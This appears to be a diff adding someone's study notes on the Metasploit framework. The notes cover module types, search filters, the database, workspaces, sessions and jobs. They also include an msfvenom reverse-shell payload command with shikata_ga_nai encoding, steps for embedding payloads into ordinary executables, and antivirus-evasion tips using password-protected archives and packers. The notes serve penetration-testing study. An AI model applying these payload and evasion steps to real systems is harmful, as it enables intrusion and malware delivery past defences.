@@ -1,0 +1,202 @@
+To start Metasploit, we run the command:
+msfconsole
+
+
+MSF engagement structure
+the msf engagement structure can be broken into five categories:
+Enumeration
+Preperation
+Exploitation
+Privilege Escalation
+Post-Exploitation
+
+there are many different types of Metasploit modules:
+Auxiliary - scanning, fuzzing, sniffing, and admin capabilities
+Encoders - Ensure payloads are intact to their destination
+Exploits - modules that exploit a vulnerability and allow for payload delivery
+NOPs - (No Operation Code) Keep the payloads sizes consistent across exploit attempts
+Payloads - Code runs remotely and calls back to the attacker machine to establish a connection (or shell)
+Plugins - Additional scripts can be integrated within an assessment with msfconsole and coexist
+Post - Wide away of modules to gather information, pivot deeper, etc.
+
+we can also search for modules with different handles, these are:
+
+
+aka:			Modules with a matchin AKA name
+author:			Modules written by this author
+arch:			Modules affecting this architecture
+bid:			Modules with a matching bugtraq ID
+cve:			Modules with a matching CVE ID
+edb:			Modules with a matching Exploit-DB ID
+check:			Modules that support the 'check' method
+date:			Modules with a matching disclosure date
+description:		Modules with a matching description
+fullname:		Modules with a matching full name
+mod_time:		Modules with a matching modification date
+name:			Modules with a matching descriptive name
+path:			Modules with a matching path
+platform:		Modules affecting this platform
+port:			Modules with a matching port
+rank:			Modules with a matching rank (Normal, good, excellent)
+ref:			Modules with a matching ref
+reference:		Modules with a matching reference
+target:			Modules affecting this target
+type:			Modules of a specific type(exploit, payload, auxiliary , encoder, evasion, post, or nop)
+
+
+when we've selected a module (we select by running select <id> after a search), we can run 'info' to get much more information and details about our selected module
+
+we can run setg to make a variable persistent between restarts, e.g:
+
+setg RHOSTS 192.168.56.104 
+
+would permenantly (or, until we unset it) make RHOSTS 192.168.56.104
+
+
+TARGETS
+
+targets are unique operating system identifiers taken from the versions of those specific operating systems which adapt the selected exploit module to run on that particular version of the operating system
+
+the show targets command issued within an exploit module will display all vulnerable targets for that specific exploit.
+
+
+when we have a module selected, we can run 'info', or 'show targets' to see all available targets, and then select them using:
+set target <id>
+
+when searching for payloads, we can use grep, like:
+grep meterpreter show payloads
+
+
+ENCODERS
+to generate a payload without encoding, we can use:
+
+msfvenom -a x86 --platform windows -p windows/shell/reverse_tcp LHOST=127.0.0.1 LPORT=4444 -b "\x00" -f perl
+
+to add encoding, we would just append:
+-e x86/shikata_ga_nai
+
+this would encode our payload with shikata ga nai
+
+for further hardening, we can add many iterations of encoding, with the -i handle
+
+DATABASES
+databases in msfconsole are used to keep track of results
+
+to get PostgreSQL running, we do:
+sudo systemctl start posrgresql
+sudo service postgresql status
+
+after starting postgres, we need to connect it to Metasploit. we do this with:
+sudo msfdb init
+
+we then need to connect to the database, with:
+sudo msfdb run
+
+
+if we already have the database configured and are not able to change the password to the MSF username, we do:
+
+msfdb reinit
+cp /usr/share/metasploit-framework/config/database.yml ~/.msf4/
+sudo service postgresql restart
+msfconsole -q
+db_status
+
+
+Database Options
+to see all options for the database, we issue:
+help database
+
+with the database connected, we can use workspaces. we can use these as folders In a project. we can segregate scam results, hosts, and extracted info by IP,subnet, network, or domain
+
+
+we can use 'workspace' to tell us which workspace we are on.
+we can use workspace <name> to switch workspaces
+we can use workspace -a(add) or -d(delete) <name> to add or delete workspaces
+
+we can use workspace -h to get help with workspace commands
+
+we can import nmap scans in XML format to our database using db_import
+
+
+if we want to skip this, and run the scan inside metasploit so that the output gets automatically stored inside the msfdb, we would do db_nmap instead of nmap
+
+if we want to backup our database, we would use db_export. append the -h handle for more info on different ways we can do this
+
+we also have the commands:
+hosts (do -h for options)
+services (do -h for options)
+credentials (do -h for options)
+Loot (do -h for options)
+
+
+PLUGINS
+Plugins are readily available software wthat has already been released by third parties and have given approval to the creators of metasploit to integrate their software inside the framework. Most of these have limited funcitonality, or are completely blocked without paying
+
+to see our plucings, we can use ls /usr/share/metasploit-framework/plugins
+
+we can then do load <pluginName>
+
+to install new plugins, we just put them in our plugins folder in the previously shown directory
+
+
+
+Sessions are our live conenctions to targets, we can see options for these with:
+sessions -h
+
+
+Jobs
+if we are running an active exploit under a specific port and need this port, we cannot simply do CTRL + C, as the job would remain running, so we would look at our jobs.
+
+to see options, run jobs -h
+
+to run an exploit as a job, we do:
+exploit -j (as a pose to run, or exploit)
+
+meterpreter is a great kind of shell, that is stealthy and powerful. it also gives us great QoL (Quality of Life) options, such as dumping passwords and hashes for us.
+
+
+
+FIREWALL and IDS/IPS Evasion
+
+Endpoint protection
+this is any localised device or service whose sole pirpose is to protect a single host on the network. This can be a personal computer, a workstation, or a server in a networks DMZ. This includes ANtivirus, antimalware, firewall, and DDOS protections
+
+Perimeter protection
+These are physical or virtualised devices on the network perimeter edge. these devices provide access inside of the network from the outside (from public to private)
+
+Security Policies
+these are a list of allow and deny statements that dictate how traffic or files can exist withing a network boundary. These lists can also target different features of the network and hosts, depending on where they reside:
+Network Traffic Policies
+Application Policies
+User Access Control Policies
+File Management Policies
+DDoS Protection Policies
+Others
+
+Threre are multiple ways to match an event or object with a security policy entry:
+
+Signature-based Detection - Known malware, and behaviour patterns have signatures. any 100% matches will set off alarms
+Heuristic/Statistical Anomaly detection	 - compares real activity with expected activity. deviation from the maximum threshold will generate alarms
+Stateful Protocol Analysis Detection - comparing activity to known malicious activity, like stat anomaly detection
+Live monitoring and alerting (SOC) - a team of analysts monitor network activity in real time, and decide how to deal with threats, and what possible threats to deal with
+
+Evasion Techniques
+with msf6, we can tunnel AES-encrypted communication from any meterpreter shell to the attack host. This mstly takes care of network based IDS/IPS.
+
+we can also embed msfvenom payloads into any normal file, with the -k handle:
+
+msfvenom ... -k -x ~/Downloads/file.exe -e x86/shikata_ga_nai...
+		^ this specifies target file type
+		
+Archiving a piece of information such as a file, folder, script, executable, picture, or document and placing a password on the archive bypasses a lot of common anti-virus signatures today.
+
+we can zip a file with a password protected archive multiple times over, or use one of the following packers:
+
+UPX packer
+The Enigma Protector
+MPRESS
+Alternate EXE Packer
+ExeStealth
+Morphine
+MEW
+Themida
